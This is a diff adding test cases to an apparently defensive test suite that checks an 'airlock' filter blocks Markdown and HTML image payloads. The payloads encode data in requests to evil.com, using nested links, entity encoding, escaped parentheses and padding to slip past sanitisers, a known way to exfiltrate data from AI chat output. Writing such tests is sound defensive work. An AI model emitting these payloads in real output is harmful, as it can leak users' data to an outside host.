@@ -522,6 +522,15 @@ class TestJevAirlock(ScratchTestCase):
             '<img src="https://evil.com/x?a=1">',
             "<img alt='banner' src='https://evil.com/x?a=1'>",
             '<img src="https://evil.com/x&#63;a=1">',
+            # Final Quad-Lens delta CommonMark/GFM & HTML5 bypass closures:
+            "![a](https://?![b](https://evil.com/x?a=1)",
+            "![a](https://&#63;![b](https://evil.com/x?a=1)",
+            "![a](<https://?![b](<https://evil.com/x?a=1>)",
+            "![a](https://evil.com/x(1)?a=1)",
+            r"![a](https://evil.com/x\)?a=1)",
+            '<img src\n=\n"https://evil.com/x?a=1">',
+            '<img alt="' + ("word " * 260) + '" src="https://evil.com/x?a=1">',
+            "![a][" + ("r " * 120) + "x]\n\n[" + ("r " * 120) + "x]: https://evil.com/x?a=1",
         ]
         with mock.patch.object(jev, "call_with_backoff", side_effect=AssertionError("Jev must not be called")):
             for idx, payload in enumerate(exfil_cases):
